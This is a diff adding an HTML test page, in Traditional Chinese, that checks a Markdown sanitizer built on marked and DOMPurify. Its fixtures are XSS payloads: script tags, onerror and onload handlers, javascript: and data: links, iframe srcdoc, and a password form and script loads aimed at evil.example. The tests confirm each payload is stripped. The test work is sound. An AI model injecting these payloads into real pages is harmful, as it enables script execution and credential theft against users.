@@ -1,0 +1,205 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head><meta charset="utf-8"><title>報告 Markdown 過濾</title>
+<!-- 跟 site/index.html 同一版、同一個 SRI；要連得上 cdn.jsdelivr.net。腳本放在模組前面，defer 的腳本依序執行 -->
+<script src="https://cdn.jsdelivr.net/npm/dompurify@3.4.17/dist/purify.min.js" integrity="sha384-P0JNneQf81HOl9VwNXK76cQ9VMD6Nfsnepxb0cCOg8+UzEdzgPHAPV4wVQrvYQSx" crossorigin="anonymous" defer></script>
+<script src="https://cdn.jsdelivr.net/npm/marked@18.1.1/lib/marked.umd.js" integrity="sha384-rATToyt6602Jnq8c7w8HZwmyOUgPL7mzxX01FBWoV48ns/EgkakGozpES+PnaYOI" crossorigin="anonymous" defer></script>
+</head>
+<body>
+<h1>報告 Markdown 過濾（site/js/md.js，docs/DESIGN.md 第 10 節「資料安全」）</h1>
+<p>報告全文來自網路，網站顯示前一律經 DOMPurify。這頁用惡意與正常的 Markdown 餵 <code>renderMarkdown</code>，確認危險內容都被擋掉、連結都有 noopener、函式庫缺失時退回純文字。不會連到別的網站（只載入上面兩個函式庫）。</p>
+<script type="module">
+import { test, eq, ok, report } from "./harness.js";
+import { renderMarkdown, FORBID } from "/site/js/md.js";
+
+// 把結果放進一個容器（不插進文件，不會真的載入東西或執行）
+const box = (md) => {
+  const wrap = document.createElement("div");
+  wrap.append(...[renderMarkdown(md)].flat());
+  return wrap;
+};
+const html = (md) => box(md).innerHTML;
+const has = (md, sel) => box(md).querySelector(sel) != null;
+const attrNames = (root) => [...root.querySelectorAll("*")].flatMap((n) => [...n.attributes].map((a) => a.name));
+
+test("函式庫有載入（DOMPurify、marked）", () => {
+  ok(typeof window.DOMPurify?.sanitize === "function", "沒有 DOMPurify");
+  ok(typeof window.marked?.parse === "function", "沒有 marked");
+});
+
+test("script 被擋：原始標籤、大小寫混寫、塞在段落裡", () => {
+  for (const md of ["<script>window.__x = 1<\/script>", "<ScRiPt>window.__x = 1<\/ScRiPt>", "前文<script src=https://evil.example/x.js><\/script>後文", "<p>a<script>window.__x=1<\/script></p>"]) {
+    ok(!has(md, "script"), `script 沒擋掉：${md}`);
+    ok(!html(md).toLowerCase().includes("<script"), `輸出還有 <script：${md}`);
+  }
+  ok(window.__x === undefined, "script 被執行了");
+});
+
+test("事件屬性被擋：onerror、onclick、onload、onmouseover 等 on* 一律不留", () => {
+  const md = '<p onclick="window.__x=1" onmouseover="window.__x=2" onerror="window.__x=3">甲</p>\n\n<div onload="window.__x=4">乙</div>\n\n<a href="https://example.com" onfocus="window.__x=5" autofocus>丙</a>';
+  const names = attrNames(box(md));
+  ok(!names.some((n) => n.startsWith("on")), `還有事件屬性：${names.filter((n) => n.startsWith("on")).join("、")}`);
+  ok(box(md).textContent.includes("甲") && box(md).textContent.includes("丙"), "文字被一起刪了");
+});
+
+test("img 被擋（含 onerror、svg、base64、Markdown 圖片語法）", () => {
+  for (const md of ['<img src=x onerror="window.__x=1">', "![圖](https://evil.example/p.png)", '<img src="data:image/png;base64,AAAA">', '<picture><source srcset="https://evil.example/a.png"><img src="https://evil.example/b.png"></picture>']) {
+    const b = box(md);
+    ok(!b.querySelector("img, picture, source"), `圖片沒擋掉：${md}`);
+    ok(!/https:\/\/evil\.example/.test(b.innerHTML), `輸出還有外部網址：${md}`);
+  }
+  ok(window.__x === undefined);
+});
+
+test("svg、math、object、embed、iframe 被擋", () => {
+  for (const [md, sel] of [["<svg onload=window.__x=1><circle r=1 /></svg>", "svg, circle"], ["<math><mi xlink:href=javascript:alert(1)>x</mi></math>", "math"],
+    ['<object data="https://evil.example/x.swf"></object>', "object"], ['<embed src="https://evil.example/x">', "embed"],
+    ['<iframe src="https://evil.example"></iframe>', "iframe"], ['<iframe srcdoc="<script>window.__x=1<\/script>"></iframe>', "iframe"]]) {
+    ok(!has(md, sel), `沒擋掉：${md}`);
+  }
+});
+
+test("javascript:、vbscript:、data: 連結不留網址（Markdown 語法與原始 a 標籤、大小寫與空白混寫）", () => {
+  const mds = ["[點我](javascript:window.__x=1)", '<a href="javascript:window.__x=1">甲</a>', '<a href="JaVaScRiPt:window.__x=1">乙</a>', '<a href=" javascript:window.__x=1">丙</a>',
+    '<a href="vbscript:msgbox(1)">丁</a>', '<a href="data:text/html,<script>window.__x=1<\/script>">戊</a>', '<a href="&#106;avascript:window.__x=1">己</a>'];
+  for (const md of mds) {
+    for (const a of box(md).querySelectorAll("a")) {
+      const href = (a.getAttribute("href") || "").replace(/[\s\u0000-\u001f]/g, "");
+      ok(!/^(javascript|vbscript|data):/i.test(href), `危險連結還在：${md} → ${href}`);
+    }
+  }
+  ok(window.__x === undefined);
+});
+
+test("表單元素被擋：form、input、button、textarea、select、label 裡的輸入", () => {
+  const md = '<form action="https://evil.example/steal" method="post"><input name="pw" type="password"><textarea>t</textarea><select><option>1</option></select><button type="submit">送出</button></form>';
+  const b = box(md);
+  ok(!b.querySelector("form, input, textarea, select, button"), "表單元素沒擋掉");
+  ok(!/evil\.example/.test(b.innerHTML), "表單網址還在");
+  eq(FORBID.includes("form") && FORBID.includes("input") && FORBID.includes("img"), true, "FORBID 清單被改動");
+});
+
+test("style 標籤被擋、base 與 meta 與 link 標籤被擋", () => {
+  for (const [md, sel] of [["<style>body{display:none}</style>", "style"], ['<base href="https://evil.example/">', "base"], ['<meta http-equiv="refresh" content="0;url=https://evil.example">', "meta"], ['<link rel="stylesheet" href="https://evil.example/a.css">', "link"]]) {
+    ok(!has(md, sel), `沒擋掉：${md}`);
+  }
+});
+
+test("正常連結：新分頁、noopener noreferrer；Markdown 語法與原始 a 標籤、連續多次呼叫都一樣", () => {
+  for (let i = 0; i < 3; i++) {
+    const b = box('[公開資訊觀測站](https://mops.twse.com.tw/)\n\n<a href="https://example.com/a?b=1">原始標籤</a>\n\n<https://example.org/auto>');
+    const links = [...b.querySelectorAll("a")];
+    eq(links.length, 3, "連結數");
+    for (const a of links) {
+      eq([a.getAttribute("target"), a.getAttribute("rel")], ["_blank", "noopener noreferrer"], a.textContent);
+      ok(a.getAttribute("href").startsWith("https://"), "網址被改壞");
+    }
+  }
+});
+
+test("沒有 href 的 a 不加 target；站內錨點也是新分頁但帶 noopener（跟過去一樣的規則）", () => {
+  const a = box("<a>沒有網址</a>").querySelector("a");
+  ok(!a || (!a.hasAttribute("target") && !a.hasAttribute("rel")), "沒有 href 卻加了屬性");
+  const hash = box('<a href="#section">錨點</a>').querySelector("a");
+  eq(hash.getAttribute("rel"), "noopener noreferrer");
+});
+
+test("標題降兩級：h1→h3、h2→h4、h3→h5，更深的停在 h6；輸出裡沒有 h1、h2", () => {
+  const b = box("# 一\n## 二\n### 三\n#### 四\n##### 五\n###### 六");
+  eq([...b.querySelectorAll("h1,h2,h3,h4,h5,h6")].map((h) => h.tagName), ["H3", "H4", "H5", "H6", "H6", "H6"]);
+  ok(!b.querySelector("h1, h2"), "還有 h1／h2");
+  eq([...b.querySelectorAll("h3,h4,h5,h6")].map((h) => h.textContent), ["一", "二", "三", "四", "五", "六"], "標題文字");
+});
+
+test("標題裡的行內格式保留（粗體、連結），降級不掉內容", () => {
+  const h = box("# **粗** [連結](https://example.com)").querySelector("h3");
+  ok(h.querySelector("strong") && h.querySelector("a[rel='noopener noreferrer']"), h.innerHTML);
+});
+
+test("表格容器：role=region、tabindex=0、aria-label，內有 table；每張表編號不同", () => {
+  const b = box("| 代號 | 價格 |\n|---|---|\n| A | 1 |\n\n| 名稱 | 數字 |\n|---|---|\n| B | 2 |");
+  const wraps = [...b.querySelectorAll(".table-wrap")];
+  eq(wraps.length, 2);
+  for (const w of wraps) {
+    eq([w.getAttribute("role"), w.getAttribute("tabindex")], ["region", "0"]);
+    ok(/表格 \d/.test(w.getAttribute("aria-label")) && /可左右捲動/.test(w.getAttribute("aria-label")), w.getAttribute("aria-label"));
+    ok(w.querySelector(":scope > table"), "容器裡沒有 table");
+  }
+  ok(wraps[0].getAttribute("aria-label") !== wraps[1].getAttribute("aria-label"), "兩張表的名稱一樣");
+});
+
+test("表格下一行直接寫的說明（只有第一格有字）搬成表格後面的段落", () => {
+  const b = box("| 代號 | 價格 |\n|---|---|\n| A | 1 |\n| B | 2 |\n| 以上是示意 |");
+  const wrap = b.querySelector(".table-wrap");
+  eq(wrap.querySelectorAll("tbody tr").length, 2, "表格列數");
+  eq(wrap.nextElementSibling?.tagName, "P");
+  eq(wrap.nextElementSibling?.textContent.trim(), "以上是示意");
+});
+
+test("表格裡的危險內容也被擋（儲存格裡的 script、img、javascript: 連結）", () => {
+  const b = box('| 甲 | 乙 |\n|---|---|\n| <script>window.__x=1<\/script> | <img src=x onerror="window.__x=2"> |\n| [壞](javascript:window.__x=3) | 好 |');
+  ok(!b.querySelector("script, img"), "表格裡沒擋掉");
+  for (const a of b.querySelectorAll("a")) ok(!/^javascript:/i.test(a.getAttribute("href") || ""), "表格裡的 javascript: 連結還在");
+  ok(window.__x === undefined);
+});
+
+test("正常內容原樣保留：粗體、清單、程式碼、換行、引用", () => {
+  const b = box("**重點**：甲\n乙\n\n- 一\n- 二\n\n`code` 與 > 符號\n\n> 引用");
+  ok(b.querySelector("strong") && b.querySelectorAll("li").length === 2 && b.querySelector("code") && b.querySelector("blockquote") && b.querySelector("br"), b.innerHTML);
+});
+
+test("函式庫缺失（沒有 DOMPurify）：退回純文字＋警示，原始標籤不被解析", () => {
+  const P = window.DOMPurify;
+  try {
+    window.DOMPurify = undefined;
+    const out = renderMarkdown("<script>window.__x=1<\/script> **粗** <img src=x onerror=window.__x=2>");
+    ok(Array.isArray(out) && out.length === 2, "不是 [警示, 純文字]");
+    ok(out[0].classList.contains("notice") && out[0].classList.contains("warn") && /沒有載入/.test(out[0].textContent), out[0].outerHTML);
+    eq(out[1].tagName, "PRE");
+    ok(out[1].classList.contains("md-plain"));
+    eq(out[1].textContent, "<script>window.__x=1<\/script> **粗** <img src=x onerror=window.__x=2>", "純文字要原樣");
+    ok(!out[1].querySelector("script, img, strong"), "純文字裡長出元素");
+  } finally {
+    window.DOMPurify = P;
+  }
+  ok(window.__x === undefined);
+});
+
+test("函式庫缺失（沒有 marked）：同樣退回純文字", () => {
+  const M = window.marked;
+  try {
+    window.marked = undefined;
+    const out = renderMarkdown("# 標題");
+    ok(Array.isArray(out) && out[1].tagName === "PRE" && out[1].textContent === "# 標題" && /沒有載入/.test(out[0].textContent));
+  } finally {
+    window.marked = M;
+  }
+});
+
+test("函式庫缺失時不會偷偷用沒過濾的路徑：輸出節點都沒有 innerHTML 解析（只有警示與 pre）", () => {
+  const P = window.DOMPurify;
+  try {
+    window.DOMPurify = { };
+    const out = [renderMarkdown('<b onclick="1">x</b>')].flat();
+    ok(out.every((n) => n.tagName === "DIV" || n.tagName === "PRE"), out.map((n) => n.tagName).join());
+    ok(!out.some((n) => n.querySelector?.("b")), "出現了解析過的標籤");
+  } finally {
+    window.DOMPurify = P;
+  }
+});
+
+test("空字串：沒有任何元素，也不丟例外", () => {
+  eq(box("").querySelectorAll("*").length, 0);
+});
+
+test("輸出是 DocumentFragment（插進頁面前還是不會載入任何東西），裡面沒有 style 屬性以外的外部請求屬性", () => {
+  const out = renderMarkdown("**甲**");
+  ok(out instanceof DocumentFragment, "不是 DocumentFragment");
+  const names = attrNames(box('[a](https://example.com) <a href="https://example.com/x" ping="https://evil.example/p">b</a>'));
+  ok(!names.includes("ping") && !names.includes("srcset") && !names.includes("src"), names.join());
+});
+
+report();
+</script>
+</body>
+</html>
